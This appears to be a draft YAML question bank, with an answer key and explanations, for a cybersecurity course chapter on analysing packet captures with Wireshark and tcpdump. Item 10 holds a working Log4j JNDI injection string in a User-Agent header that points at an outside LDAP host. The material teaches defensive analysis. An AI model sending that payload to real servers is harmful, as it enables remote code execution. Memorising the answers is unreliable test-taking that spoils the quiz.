@@ -1,0 +1,416 @@
+chapter: 43-pcap-analysis
+questions:
+  # ------------------------------------------------------------------ 1
+  - id: ccnacyber-qz-43-01
+    objective: "4.7.2"
+    difficulty: 1
+    status: draft
+    type: single
+    stem:
+      en: |
+        After an alert about possible data theft, an analyst at a logistics company opens a six-hour PCAP of the internet link in Wireshark. Before reading packets one by one, she wants a table of every pair of hosts that communicated, with the packets and bytes they exchanged, when each exchange started and how long it lasted, to find the external destination that received the most data.
+
+        Which Wireshark feature should she open?
+    body:
+      options:
+        - { id: a, text: { en: "Statistics > Protocol Hierarchy" } }
+        - { id: b, text: { en: "Statistics > Conversations" } }
+        - { id: c, text: { en: "Statistics > Endpoints" } }
+        - { id: d, text: { en: "Analyze > Follow > TCP Stream" } }
+    answer: { optionId: b }
+    explanation:
+      correct:
+        en: "A conversation is the traffic between two specific endpoints. The Conversations window lists each pair with its packet and byte counters, its start time and its duration, so sorting by bytes shows at once which external destination received the most data from which internal host."
+      options:
+        a: { en: "Protocol Hierarchy shows which protocols are present in the capture and in what proportion. It does not list hosts or pairs of hosts." }
+        c: { en: "Endpoints lists every address seen with its traffic volume, one address per line. It does not show who talked to whom, nor when an exchange started or how long it lasted." }
+        d: { en: "Follow TCP Stream reassembles the data of one connection that the analyst has already selected. It is the step after triage, not an overview of the whole capture." }
+    references:
+      - title: "8.5. Conversations"
+        url: https://www.wireshark.org/docs/wsug_html_chunked/ChStatConversations.html
+
+  # ------------------------------------------------------------------ 2
+  - id: ccnacyber-qz-43-02
+    objective: "4.7.6"
+    difficulty: 1
+    status: draft
+    type: single
+    stem:
+      en: |
+        Shortly after a suspicious request to web server 10.20.1.15, a network IDS reports that the server downloaded a file over HTTP from 198.51.100.40. In Follow TCP Stream, the analyst displays the response body as a hex dump. The exhibit shows its first bytes.
+
+        What type of file did the server download?
+    exhibits:
+      - id: ex1
+        title: { en: "Response body, first bytes (hex dump)" }
+        body:
+          en: |
+            ```text
+            00000000  7f 45 4c 46 02 01 01 00  00 00 00 00 00 00 00 00   .ELF............
+            00000010  02 00 3e 00 01 00 00 00                            ..>.....
+            ```
+    body:
+      options:
+        - { id: a, text: { en: "A Windows executable (PE)" } }
+        - { id: b, text: { en: "A ZIP archive" } }
+        - { id: c, text: { en: "A Linux executable (ELF)" } }
+        - { id: d, text: { en: "A PDF document" } }
+    answer: { optionId: c }
+    explanation:
+      correct:
+        en: "The four magic bytes 7F 45 4C 46 (0x7F followed by the letters E, L, F) open every ELF file, the executable format of Linux. A web server that fetches an executable right after a suspicious request is a classic sign of a second-stage download."
+      options:
+        a: { en: "A Windows executable starts with MZ (4D 5A), not with 7F 45 4C 46." }
+        b: { en: "A ZIP archive starts with PK (50 4B 03 04)." }
+        d: { en: "A PDF document starts with %PDF (25 50 44 46)." }
+    references:
+      - title: "elf(5) - Linux manual page"
+        url: https://man7.org/linux/man-pages/man5/elf.5.html
+
+  # ------------------------------------------------------------------ 3
+  - id: ccnacyber-qz-43-03
+    objective: "4.7.3"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        Server 10.20.1.10 of an engineering firm accepts SSH from the internet. Its authentication log shows a failed logon with a different user name about every two seconds. The analyst filters the edge capture to show only the SYN packets sent by the external host (exhibit); the server answered each of them with a SYN/ACK.
+
+        What does the sequence of source ports show?
+    exhibits:
+      - id: ex1
+        title: { en: "Wireshark packet list, filter: ip.src == 198.51.100.61 and tcp.flags.syn == 1 and tcp.flags.ack == 0" }
+        body:
+          en: |
+            ```text
+            No.   Time     Source         Destination  Protocol  Info
+            2201  60.0121  198.51.100.61  10.20.1.10   TCP       50110 → 22 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            2240  62.1187  198.51.100.61  10.20.1.10   TCP       50111 → 22 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            2286  64.2203  198.51.100.61  10.20.1.10   TCP       50112 → 22 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            2331  66.3359  198.51.100.61  10.20.1.10   TCP       50113 → 22 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            2378  68.4412  198.51.100.61  10.20.1.10   TCP       50114 → 22 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            ```
+    body:
+      options:
+        - { id: a, text: { en: "The client retransmits one connection request because the server's replies never reach it." } }
+        - { id: b, text: { en: "The client opens a new TCP connection for each attempt, and its operating system takes a new ephemeral port each time." } }
+        - { id: c, text: { en: "The client probes five different services of the server, one service for each source port." } }
+        - { id: d, text: { en: "The client sends crafted packets, because an ordinary client keeps the same source port for all its connections." } }
+    answer: { optionId: b }
+    explanation:
+      correct:
+        en: "A TCP connection is defined by its pair of sockets, so a new source port means a new connection. The ports 50110 to 50114 are in the Dynamic Ports range (49152-65535) that client operating systems use for ephemeral ports, and they grow by one per connection: one new SSH session every two seconds, which matches the failed logons of a password-guessing attack."
+      options:
+        a: { en: "A retransmitted SYN belongs to the same connection, so it keeps the same source port. And the server did answer every SYN; the stem says so." }
+        c: { en: "The service is identified by the destination port, which is 22 in every packet: the client targets one service, SSH. The source port is chosen by the client." }
+        d: { en: "Ordinary clients pick a new ephemeral port for each connection, which is what the exhibit shows. A fixed source port reused for many connections is the sign of a crafting tool." }
+    references:
+      - title: "RFC 9293: Transmission Control Protocol (TCP)"
+        url: https://www.rfc-editor.org/rfc/rfc9293.html
+      - title: "RFC 6335: Internet Assigned Numbers Authority (IANA) Procedures for the Management of the Service Name and Transport Protocol Port Number Registry"
+        url: https://www.rfc-editor.org/rfc/rfc6335.html
+
+  # ------------------------------------------------------------------ 4
+  - id: ccnacyber-qz-43-04
+    objective: "4.7.5"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        Workstation 10.1.8.40 of an insurance company resolves names through the internal resolver 10.1.1.53. In two hours it sent about 3,600 queries like those in the exhibit, all under t.example.net, a domain the company does not deal with. The long first label is different in every query.
+
+        What does this use of DNS most likely indicate?
+    exhibits:
+      - id: ex1
+        title: { en: "Wireshark packet list, filter: ip.src == 10.1.8.40 and dns.flags.response == 0" }
+        body:
+          en: |
+            ```text
+            No.   Time      Source     Destination  Protocol  Info
+            4410  301.2201  10.1.8.40  10.1.1.53    DNS       Standard query 0x1f3a TXT ke2c24dsnfrws3thfvsheylgoqxhq3dtpb6fasydaqkaabqa.0001.t.example.net
+            4417  303.2254  10.1.8.40  10.1.1.53    DNS       Standard query 0x1f3b TXT baaaaabbabro5hlilyaqaaeqaqaaaeyababfwq3pnz2gk3tul5khs.0002.t.example.net
+            4425  305.2309  10.1.8.40  10.1.1.53    DNS       Standard query 0x1f3c TXT obsxgxjopbwwyifcaqbcriaaaiaaaaaaaaaaaaaaaaaaaaaaaaaaa.0003.t.example.net
+            ```
+    body:
+      options:
+        - { id: a, text: { en: "A DNS amplification attack that uses the internal resolver to flood a victim with large responses" } }
+        - { id: b, text: { en: "Malware that tries algorithm-generated domain names until one of them resolves to its controller" } }
+        - { id: c, text: { en: "An attempt to obtain a copy of the whole example.net zone through the internal resolver" } }
+        - { id: d, text: { en: "Data encoded in the query names and carried to the server authoritative for t.example.net: a DNS tunnel" } }
+    answer: { optionId: d }
+    explanation:
+      correct:
+        en: "The resolver forwards every query for t.example.net to the server authoritative for that zone, which the attacker controls. Long first labels made only of the letters a-z and digits 2-7 (Base32), a sequence number in the second label, TXT queries at a steady rate and thousands of unique names under one domain are the marks of data carried inside DNS, a covert channel that passes wherever DNS is allowed."
+      options:
+        a: { en: "Amplification sends small queries with the victim's spoofed address to open resolvers, so that large responses flood the victim. Here a single workstation queries its own resolver, from its real address." }
+        b: { en: "A domain generation algorithm produces many different registered domains, most of which do not resolve. Here every name is under the same domain, with a counter: the names carry data, they do not look for a controller." }
+        c: { en: "A zone copy is a single AXFR query, carried over TCP, sent to a server of the zone. These are thousands of TXT queries for different names." }
+    references:
+      - title: "RFC 1035: Domain names - implementation and specification"
+        url: https://www.rfc-editor.org/rfc/rfc1035.html
+
+  # ------------------------------------------------------------------ 5
+  - id: ccnacyber-qz-43-05
+    objective: "4.7.1"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        The internet firewall of a university performs PAT: all inside hosts reach the internet with the address 203.0.113.10. A threat intelligence feed lists 198.51.100.9 as a command-and-control server. In a capture of the outside segment, the analyst finds a TCP connection from 203.0.113.10, source port 61022, to 198.51.100.9 port 8443, opened at 14:02:37.
+
+        How can the analyst identify the inside host that opened the connection?
+    body:
+      options:
+        - { id: a, text: { en: "Read the source MAC address of the connection's packets in the outside capture, and look it up in the switch tables" } }
+        - { id: b, text: { en: "Look up 203.0.113.10 in the lease log of the university's DHCP server for the time of the connection" } }
+        - { id: c, text: { en: "Find the firewall translation entry that mapped an inside address and port to 203.0.113.10:61022 at that time" } }
+        - { id: d, text: { en: "Filter the outside capture with ip.src == 203.0.113.10 and follow every stream that this address opened" } }
+    answer: { optionId: c }
+    explanation:
+      correct:
+        en: "With PAT, many inside hosts share one outside address, and the firewall tells their connections apart by translating the source port. The outside address alone names no host; the translation log entry for 203.0.113.10:61022 toward 198.51.100.9:8443 at 14:02:37 gives the inside address and port, and only then can the analyst name the workstation."
+      options:
+        a: { en: "On the outside segment, the source MAC address of these frames is the firewall's outside interface: MAC addresses do not cross a routed hop." }
+        b: { en: "203.0.113.10 is the firewall's public address, shared by every inside host. The DHCP server leased inside addresses, never this one." }
+        d: { en: "Every inside host appears as 203.0.113.10 outside the firewall, so this filter shows the traffic of the whole university, not of one host." }
+    references:
+      - title: "RFC 3022: Traditional IP Network Address Translator (Traditional NAT)"
+        url: https://www.rfc-editor.org/rfc/rfc3022.html
+
+  # ------------------------------------------------------------------ 6
+  - id: ccnacyber-qz-43-06
+    objective: "4.6.1"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        A capture from a user VLAN of a hospital contains 214 HTTP objects, most of them pages that employees visited. The privacy policy lets only suspicious files leave the SOC, so the analyst must send the sandbox team the three executables and nothing else from the capture. In File > Export Objects > HTTP, she types .exe in the Text Filter box, and the list shows the objects in the exhibit.
+
+        What should she do to save exactly these three files?
+    exhibits:
+      - id: ex1
+        title: { en: "Export Objects > HTTP, Text Filter: .exe (Size column omitted)" }
+        body:
+          en: |
+            ```text
+            Packet  Hostname             Content Type              Filename
+            742     updates.example.org  application/x-msdownload  agent.exe
+            2877    tools.example.net    application/x-msdownload  setup.exe
+            5120    files.example.com    application/octet-stream  viewer.exe
+            ```
+    body:
+      options:
+        - { id: a, text: { en: "Click Save All, which writes the objects that the list displays, with the names of the Filename column" } }
+        - { id: b, text: { en: "Select each of the three objects in turn and click Save, choosing a file name for each object" } }
+        - { id: c, text: { en: "Use File > Export Specified Packets with Displayed selected, and send the file that it writes" } }
+        - { id: d, text: { en: "Follow the TCP stream of each object, keep Entire conversation, and save each stream as Raw" } }
+    answer: { optionId: b }
+    explanation:
+      correct:
+        en: "The Text Filter only changes which objects the dialog displays. Save writes the selected object under the name the analyst chooses, so saving the three objects one by one produces exactly the three executables, reassembled from their HTTP responses."
+      options:
+        a: { en: "Save All saves all objects, including those that the filter hides: the analyst would write the 214 objects, with the employees' browsing, which the policy forbids." }
+        c: { en: "Export Specified Packets writes a capture file of packets, not the transferred files. The Export Objects text filter does not change which packets the main window displays, so the capture would also hold the other traffic." }
+        d: { en: "With Entire conversation, the saved data mixes the client's requests with the server's responses, and the HTTP headers stay in it: none of the three files would be usable as is." }
+    references:
+      - title: "5.7. Exporting Data"
+        url: https://www.wireshark.org/docs/wsug_html_chunked/ChIOExportSection.html
+
+  # ------------------------------------------------------------------ 7
+  - id: ccnacyber-qz-43-07
+    objective: "4.7.4"
+    difficulty: 3
+    status: draft
+    type: multi
+    stem:
+      en: |
+        10.1.8.31 is a workstation in the accounting department of a retailer, and the IT department runs no scanning tools from user VLANs. A capture of the accounting VLAN contains the packets in the exhibit; the same pattern continues for every address up to 10.1.8.254.
+
+        Which two conclusions does the capture support? Choose two.
+    exhibits:
+      - id: ex1
+        title: { en: "tcpdump output (extract)" }
+        body:
+          en: |
+            ```text
+            $ tcpdump -n -r vlan8.pcap 'tcp port 445'
+            09:12:00.100114 IP 10.1.8.31.50210 > 10.1.8.10.445: Flags [S], seq 2210331, win 64240, length 0
+            09:12:00.100166 IP 10.1.8.31.50211 > 10.1.8.11.445: Flags [S], seq 8810452, win 64240, length 0
+            09:12:00.100219 IP 10.1.8.31.50212 > 10.1.8.12.445: Flags [S], seq 4471090, win 64240, length 0
+            09:12:00.100271 IP 10.1.8.31.50213 > 10.1.8.13.445: Flags [S], seq 6630217, win 64240, length 0
+            09:12:00.100690 IP 10.1.8.10.445 > 10.1.8.31.50210: Flags [R.], seq 0, ack 2210332, win 0, length 0
+            09:12:00.100734 IP 10.1.8.12.445 > 10.1.8.31.50212: Flags [S.], seq 30112877, ack 4471091, win 65535, length 0
+            09:12:00.100780 IP 10.1.8.31.50212 > 10.1.8.12.445: Flags [.], ack 1, win 1026, length 0
+            ```
+    body:
+      choose: 2
+      options:
+        - { id: a, text: { en: "10.1.8.31 probes the same service on every address of the subnet: a horizontal scan for SMB." } }
+        - { id: b, text: { en: "Each address is probed on several services, which makes this a vertical scan of the subnet." } }
+        - { id: c, text: { en: "The targeted services are the ones that listen on ports 50210 to 50213 of the probed hosts." } }
+        - { id: d, text: { en: "10.1.8.10 is protected by a firewall that dropped the probe, since its reply carries the RST flag." } }
+        - { id: e, text: { en: "A workstation with no scanning role that sweeps the subnet is most likely compromised and spreading inside the network." } }
+    answer: { optionIds: [a, e] }
+    explanation:
+      correct:
+        en: "One source, one destination port (445, SMB) and consecutive destination addresses within microseconds: a horizontal scan, which looks for every host that offers one service. Since 10.1.8.31 is an ordinary workstation and IT runs no scanner from user VLANs, the scan points to a compromised host, for example a worm or an intruder looking for SMB targets to move laterally. 10.1.8.12 answered SYN/ACK and the scanner completed the handshake: it is the next host to check."
+      options:
+        b: { en: "Every probe goes to destination port 445. A vertical scan targets many ports of one host, which this capture does not show." }
+        c: { en: "50210 to 50213 are the source ports of the scanner, ephemeral ports chosen on 10.1.8.31. The targeted service is given by the destination port, 445." }
+        d: { en: "An RST/ACK from the host itself means that the port is closed: nothing listens on 445. A firewall that drops the probe produces no reply at all, as for 10.1.8.11." }
+    references:
+      - title: "RFC 9293: Transmission Control Protocol (TCP)"
+        url: https://www.rfc-editor.org/rfc/rfc9293.html
+
+  # ------------------------------------------------------------------ 8
+  - id: ccnacyber-qz-43-08
+    objective: "4.6.1"
+    difficulty: 3
+    status: draft
+    type: ordering
+    stem:
+      en: |
+        A data loss prevention alert reports that workstation 10.1.8.50 of a design studio may have sent a confidential archive to the internet within the last hour. The analyst has only a 3 GB PCAP of the internet link for that hour. The tool that sent the archive wrote its bytes, unchanged, into a TCP connection to an external host, on a protocol that Export Objects does not support. She must recover the archive exactly as it was sent and prove that it is the original, without opening it.
+
+        Which five actions should the analyst perform in sequence? To answer, move the appropriate actions from the list of actions to the answer area and arrange them in the correct order.
+    body:
+      count: 5
+      actions:
+        - { id: conv, text: { en: "Open Statistics > Conversations, TCP, and sort by bytes to find the largest transfer from 10.1.8.50 to an external address" } }
+        - { id: objects, text: { en: "Open File > Export Objects and select the protocol of the connection to list the archive" } }
+        - { id: follow, text: { en: "Select a packet of that connection and choose Analyze > Follow > TCP Stream" } }
+        - { id: dirout, text: { en: "Select only the direction from 10.1.8.50 to the external host, and set the data format to Raw" } }
+        - { id: dirin, text: { en: "Select only the direction from the external host to 10.1.8.50, and set the data format to Raw" } }
+        - { id: save, text: { en: "Click Save as to write the displayed data to a file" } }
+        - { id: hash, text: { en: "Compute the SHA-256 hash of the saved file and compare it with the hash of the original archive on the file server" } }
+    answer: { sequence: [conv, follow, dirout, save, hash] }
+    explanation:
+      correct:
+        en: "Conversations first finds the candidate connection in a large capture: an upload makes the bytes sent by the inside host stand out. Follow TCP Stream then reassembles that connection. The archive went from the workstation to the external host, so only the client-to-server direction holds it, and Raw keeps the bytes as they crossed the wire. Save as writes them, and a matching SHA-256 hash proves that the recovered file is the original without opening it."
+      options:
+        objects: { en: "The stem says that Export Objects does not support the protocol used: the archive will not appear in any list." }
+        dirin: { en: "In an upload, the server-to-client direction carries only the external host's replies. The archive is in the client-to-server data." }
+    references:
+      - title: "8.5. Conversations"
+        url: https://www.wireshark.org/docs/wsug_html_chunked/ChStatConversations.html
+      - title: "7.2. Following Protocol Streams"
+        url: https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+
+  # ------------------------------------------------------------------ 9
+  - id: ccnacyber-qz-43-09
+    objective: "4.7.2"
+    difficulty: 3
+    status: draft
+    type: dragdrop
+    stem:
+      en: |
+        A user of a law firm opened an email attachment on workstation 10.1.8.22. The exhibit shows the workstation's traffic in the next minutes, captured on the inside interface of the firewall; 10.1.1.53 is the firm's DNS resolver. Later, the endpoint agent quarantined report.exe on the workstation.
+
+        Match each element of the intrusion with its value in the capture. Each value can be used once or not at all.
+    exhibits:
+      - id: ex1
+        title: { en: "Wireshark packet list, filter: ip.addr == 10.1.8.22 (extract)" }
+        body:
+          en: |
+            ```text
+            No.   Time      Source         Destination    Protocol  Info
+            1022  310.4410  10.1.8.22      10.1.1.53      DNS       Standard query 0x5a1c A cdn-update.example.net
+            1023  310.4790  10.1.1.53      10.1.8.22      DNS       Standard query response 0x5a1c A cdn-update.example.net A 203.0.113.80
+            1024  310.4815  10.1.8.22      203.0.113.80   TCP       50311 → 80 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            1027  310.5240  10.1.8.22      203.0.113.80   HTTP      GET /dl/report.exe HTTP/1.1
+            1310  311.9021  203.0.113.80   10.1.8.22      HTTP      HTTP/1.1 200 OK  (application/x-msdownload)
+            1402  318.0150  10.1.8.22      198.51.100.23  TCP       50318 → 9001 [SYN] Seq=0 Win=64240 Len=0 MSS=1460 WS=256 SACK_PERM
+            1403  318.0588  198.51.100.23  10.1.8.22      TCP       9001 → 50318 [SYN, ACK] Seq=0 Ack=1 Win=65535 Len=0 MSS=1460
+            1404  318.0590  10.1.8.22      198.51.100.23  TCP       50318 → 9001 [ACK] Seq=1 Ack=1 Win=262656 Len=0
+            1405  318.0601  10.1.8.22      198.51.100.23  TCP       50318 → 9001 [PSH, ACK] Seq=1 Ack=1 Win=262656 Len=64
+            ```
+    body:
+      reuse: false
+      items:
+        - { id: resolver, text: "10.1.1.53" }
+        - { id: victim, text: "10.1.8.22" }
+        - { id: dlhost, text: "203.0.113.80" }
+        - { id: c2host, text: "198.51.100.23" }
+        - { id: p80, text: "80" }
+        - { id: p9001, text: "9001" }
+        - { id: p50311, text: "50311" }
+        - { id: p50318, text: "50318" }
+      targets:
+        - { id: t1, text: { en: "Address of the server that delivered the executable" } }
+        - { id: t2, text: { en: "Address of the likely command-and-control server" } }
+        - { id: t3, text: { en: "Port on which the command-and-control server accepts connections" } }
+        - { id: t4, text: { en: "Port that the workstation chose for its command-and-control connection" } }
+    answer:
+      mapping: { t1: dlhost, t2: c2host, t3: p9001, t4: p50318 }
+    explanation:
+      correct:
+        en: "The workstation resolved cdn-update.example.net and fetched report.exe from 203.0.113.80 (packets 1024 to 1310): the delivery server. Six seconds later, the workstation itself opened a connection to 198.51.100.23 on 9001, a port that no business application uses, and sent the first data: the victim calling its controller. 9001 is the destination port of that SYN, the port the controller listens on; 50318 is the ephemeral source port that the workstation's operating system chose for it."
+      options:
+        resolver: { en: "10.1.1.53 is the firm's own resolver: it only answered the DNS query that pointed the workstation to the delivery server." }
+        victim: { en: "10.1.8.22 is the compromised workstation, the initiator of both connections, not a server of the attacker." }
+        p80: { en: "80 is the port of the web server that delivered the executable, not the command-and-control port." }
+        p50311: { en: "50311 is the workstation's ephemeral port for the download connection, not for the command-and-control connection." }
+    references:
+      - title: "RFC 9293: Transmission Control Protocol (TCP)"
+        url: https://www.rfc-editor.org/rfc/rfc9293.html
+      - title: "RFC 6335: Internet Assigned Numbers Authority (IANA) Procedures for the Management of the Service Name and Transport Protocol Port Number Registry"
+        url: https://www.rfc-editor.org/rfc/rfc6335.html
+
+  # ------------------------------------------------------------------ 10
+  - id: ccnacyber-qz-43-10
+    objective: "4.7.6"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        10.20.1.15 is the public support portal of an online retailer, a Java application in the DMZ. The perimeter firewall lets DMZ servers open outbound connections to any port. The network IDS alerts on packet 881. The analyst reads the request headers of that packet (first exhibit) and the packets that follow it (second exhibit).
+
+        What should the analyst conclude?
+    exhibits:
+      - id: ex1
+        title: { en: "Packet 881, HTTP request (Follow TCP Stream, client data)" }
+        body:
+          en: |
+            ```text
+            GET /help HTTP/1.1
+            Host: support.example.com
+            User-Agent: ${jndi:ldap://198.51.100.9:1389/a}
+            Accept: */*
+            ```
+      - id: ex2
+        title: { en: "Wireshark packet list, filter: ip.addr == 198.51.100.9" }
+        body:
+          en: |
+            ```text
+            No.  Time     Source        Destination   Protocol  Info
+            881  52.1102  198.51.100.9  10.20.1.15    HTTP      GET /help HTTP/1.1
+            883  52.1514  10.20.1.15    198.51.100.9  HTTP      HTTP/1.1 404 Not Found  (text/html)
+            884  52.1639  10.20.1.15    198.51.100.9  TCP       44120 → 1389 [SYN] Seq=0 Win=64240 Len=0 MSS=1460
+            885  52.2031  198.51.100.9  10.20.1.15    TCP       1389 → 44120 [SYN, ACK] Seq=0 Ack=1 Win=65535 Len=0 MSS=1460
+            886  52.2033  10.20.1.15    198.51.100.9  TCP       44120 → 1389 [ACK] Seq=1 Ack=1 Win=64256 Len=0
+            887  52.2041  10.20.1.15    198.51.100.9  TCP       44120 → 1389 [PSH, ACK] Seq=1 Ack=1 Win=64256 Len=14
+            ```
+    body:
+      options:
+        - { id: a, text: { en: "The attack failed, because the portal answered the request with 404 Not Found." } }
+        - { id: b, text: { en: "The request is harmless, because the suspicious string is in a header and not in the URI." } }
+        - { id: c, text: { en: "Packets 884 to 887 carry the rest of the portal's response to packet 881, from an ephemeral port." } }
+        - { id: d, text: { en: "The portal processed the string in the header and connected to the address and port it named, so it is likely compromised." } }
+    answer: { optionId: d }
+    explanation:
+      correct:
+        en: "The User-Agent carries a JNDI lookup that names 198.51.100.9 on port 1389, the pattern of attacks on Log4j (CVE-2021-44228), where a logged string makes the server fetch and run attacker-supplied code. Packet 884 is a SYN sent by the portal itself to exactly that address and port, about 50 ms after the request, and data follows: the injected string was processed. The success indicator here is the server's outbound connection, not the HTTP status, so the portal must be investigated as compromised."
+      options:
+        a: { en: "The 404 only says that /help does not exist. The payload works when the application logs the header, whatever page is requested; the outbound connection proves that it was processed." }
+        b: { en: "Any field that the application reads or logs can carry an injection. Here the header is what the server processed, as its callback shows." }
+        c: { en: "The response was packet 883, sent on the existing HTTP connection. Packet 884 is a SYN: the portal opens a new connection, to destination port 1389, as a client." }
+    references:
+      - title: "Apache Log4j Vulnerability Guidance"
+        url: https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance
+      - title: "RFC 9293: Transmission Control Protocol (TCP)"
+        url: https://www.rfc-editor.org/rfc/rfc9293.html
